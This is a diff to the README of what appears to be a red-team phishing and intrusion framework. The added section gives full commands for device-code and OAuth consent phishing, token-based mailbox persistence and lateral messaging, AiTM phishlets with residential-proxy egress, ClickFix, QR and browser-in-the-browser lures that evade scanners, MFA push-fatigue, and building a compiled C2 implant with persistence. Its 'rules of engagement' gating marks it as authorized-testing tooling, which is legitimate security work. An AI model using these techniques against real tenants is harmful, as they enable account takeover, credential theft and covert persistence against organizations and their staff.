@@ -139,6 +139,107 @@ Scanner hygiene: `landing-serve --block-scanners` answers mail-gateway
 pre-click scanners (Proofpoint/Mimecast/urlscan/bots) with a benign 404 so
 tokens and click metrics stay human-only.
 
+## Token-first operations (1.2) — device code, consent, post-capture
+
+Passwords are the least useful loot on a modern tenant; **tokens are the
+currency**. 1.2 adds the three token-first paths plus the automation that
+turns one captured grant into measured organizational impact. All of it stays
+behind the same RoE gate (authorization reference, engagement window,
+forbidden-action categories, per-action scope checks).
+
+### Device-code phishing (no lookalike domain required)
+
+The victim signs in on the **genuine** IdP page (`microsoft.com/devicelogin`,
+`google.com/device`, `<tenant>.okta.com/activate`) with full MFA — including
+number matching — and enters your code. Your poller receives access +
+refresh tokens; the refresh token survives a password reset.
+
+```
+segf --scope roe.json devicecode start --campaign wave1 --preset office \
+     --authorization <ref>            # or --client-id <your app>
+# deliver: pretext device-multifactor mail (per-target codes are injected
+# automatically) and/or landing --theme device (shows the bound code)
+segf --scope roe.json devicecode poll --campaign wave1 --authorization <ref> \
+     [--playbook impact-proof --playbook-live]
+segf --scope roe.json oauth tokens --campaign wave1      # redacted inventory
+segf --scope roe.json oauth refresh --token-id 3 --authorization <ref>
+segf --scope roe.json oauth revoke  --token-id 3 --authorization <ref>   # teardown
+```
+
+First-party preset ships for Microsoft Office; register your own app with
+`segf oauth app-manifest` (import in the Entra portal, multi-tenant audience,
+native-client redirect URI). Google device flow needs a *TVs and limited
+input devices* OAuth client (`--client-secret-env`); Okta needs a native app
+with Device Authorization + Refresh Token grants (`--okta-domain`).
+
+### Illicit consent grants
+
+Operator-registered app + PKCE; the victim clicks **Accept** on the real
+consent screen. `segf oauth consent-link --client-id ... --callback-base
+https://login.<lk>` binds a flow to a campaign target token; the redirect
+lands on the landing server's `/oauth/callback`, which redeems the code and
+stores the grant. Manual paste-back (`--flow-id` omitted, nativeclient
+redirect) is supported via `oauth consent-redeem`.
+
+### Post-capture automation (`tokenops`)
+
+Playbooks run with the victim's own delegated token (Graph/Gmail), refresh
+first, every step scope-gated and recorded as evidence:
+
+```
+segf --scope roe.json tokenops run --token-id 3 --playbook mailbox-persistence \
+     --authorization <ref> --live --set steps.2.subject_contains=invoice
+segf --scope roe.json tokenops deliver --token-id 3 --via calendar \
+     --to exec@client.example --subject "Budget sync" ...
+```
+
+Builtin playbooks: `impact-proof` (whoami + mailbox snapshot),
+`mailbox-persistence` (inbox hide-rule), `lateral-mail` (direct mail +
+calendar invite from the real mailbox), `teams-lateral` (Teams chat).
+Steps support `{steps.<name>.<idx>.<field>}` references (e.g. replying
+inside a real thread) and `--set` overrides. Dry-run is the default and
+makes no network calls. Teams delivery needs a `Chat.ReadWrite`-capable
+grant; calendar/mail need the corresponding delegated scopes at consent time.
+
+### Harder AiTM: phishlets + geo-matched egress
+
+`aitm serve --phishlet microsoft|okta|google` loads per-IdP sub-filters
+(escaped-origin JSON rewriting) and token extractors (ESTSAUTH cookies,
+Okta `sessionToken`, Google session cookies, body access tokens) into
+captures and per-victim jars. `--egress-proxy` (or `SEGF_EGRESS_PROXY`)
+tunnels AiTM/Graph/token traffic through an operator residential proxy
+template — `{country}`/`{city}` from recon geo, `{session}` sticky per
+victim — so sessions originate in the victim's geography instead of your VPS.
+
+### Delivery that misses the scanner
+
+- **ClickFix** — `landing-serve --theme clickfix --clickfix-command <cradle>`
+  or `segf lures clickfix` (standalone page; Windows Run / macOS Spotlight
+  instructions, clipboard copy on the fake CAPTCHA click). Per-target
+  `{token}` substitution supported.
+- **Quishing** — `segf lures quish --url <landing> --out doc.pdf` (QR drawn
+  as PDF vectors) or HTML; phones sit outside gateway URL rewriting.
+- **BitB** — `landing-serve --theme bitb --bitb-url <real IdP URL>` renders
+  a pixel-faithful fake browser window around the capture form.
+- **Domain aging** — set `"min_infra_age_days": 14` in the RoE and live sends
+  refuse landing/sender domains younger than that (RDAP); `infra health
+  --min-age-days 14` reports the same check.
+
+### Compiled implant + fatigue
+
+`segf beacon-cs --url ... --psk-env SEGF_C2_PSK --out beacon.cs --exe beacon.exe`
+builds a native C#/.NET implant (csc or dotnet SDK): same v2 protocol and
+task set as the PowerShell beacon (`cmd`, `sysinfo`, `download`, `upload`,
+`ps`, `persist`, `sleep`, `jitter`), state persisted beside the exe, no
+interpreter on target. `segf fatigue run --target-token ... --okta-domain ...`
+runs MFA push-fatigue cycles against Okta tenants without number matching
+(Entra has no equivalent API trigger — AiTM/device-code are the Entra paths).
+
+Reports gain a Critical finding per OAuth-token campaign
+("refresh grant survives password reset") with revoke-consent remediation,
+and token evidence is redacted to lengths + SHA-256 prefixes like every
+other secret.
+
 ## Scope file
 
 See `examples/scope.example.json` (lab) or `examples/scope.real.template.json` (live IdP hosts pre-listed for AiTM). Mandatory: `engagement`, `client`,
@@ -162,7 +263,7 @@ systems you are contracted to test, within the signed RoE.
 ## Tests
 
 ```bash
-python tests/test_smoke.py     # 75 checks, loopback only, temp DB (incl. live PS-beacon & AiTM/DNS flows where the host allows)
+python tests/test_smoke.py     # 106 checks, loopback only, temp DB (incl. live PS/C# beacon, fake-IdP device-code/consent, fake-Graph playbook, AiTM/DNS flows where the host allows)
 ```
 
 Covers scope gates, import/scoring, DNS codec, DKIM, pretext rendering,
